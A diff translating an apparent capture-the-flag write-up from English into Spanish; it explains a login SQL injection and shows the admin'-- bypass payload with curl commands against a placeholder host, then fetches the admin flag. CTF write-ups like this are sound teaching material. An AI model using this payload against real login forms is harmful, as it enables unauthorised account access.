@@ -1,34 +1,36 @@
-# Writeup: Hacker's Haven: SQL Injection
+# Solución: Hacker's Haven: SQL Injection
 
-## Attack vector
+## Vector de ataque
 
-`POST /login` concatenates `username` and `password` into the SQL query. Any row returned logs
-the user in as that row's username; the admin panel (`/admin`) shows the flag to the `admin` user.
+`POST /login` concatena `username` y `password` en la consulta SQL. Cualquier fila devuelta inicia
+sesión con el nombre de usuario de esa fila; el panel de administración (`/admin`) muestra la flag al
+usuario `admin`.
 
-## Tools
+## Herramientas
 
-- `curl` (or a browser)
+- `curl` (o un navegador)
 
-## Steps
+## Pasos
 
-### 1. Bypass the login as admin
+### 1. Saltarse el login como admin
 
 ```bash
-curl -s -i -c jar.txt -d "username=admin'--&password=x" http://TARGET/login
+curl -s -i -c jar.txt -d "username=admin'--&password=x" http://OBJETIVO/login
 # HTTP/1.0 302 Found
 # Location: /admin
 # Set-Cookie: session=...
 ```
 
-`admin'--` closes the string and comments out the password check, so the query returns the admin row.
+`admin'--` cierra la cadena y comenta la comprobación de la contraseña, así que la consulta devuelve la
+fila del administrador.
 
-### 2. Open the admin panel with that session
+### 2. Abrir el panel de administración con esa sesión
 
 ```bash
-curl -s -b jar.txt http://TARGET/admin
+curl -s -b jar.txt http://OBJETIVO/admin
 # <h1>Admin panel</h1><p>Forum secret: CTF{...}</p>
 ```
 
-## Flag
+## La flag
 
-Generated for each lab instance: `CTF{SQL_injection_is_so_ez_<16 hex chars>}`.
+Se genera para cada instancia del reto: `CTF{SQL_injection_is_so_ez_<16 caracteres hexadecimales>}`.
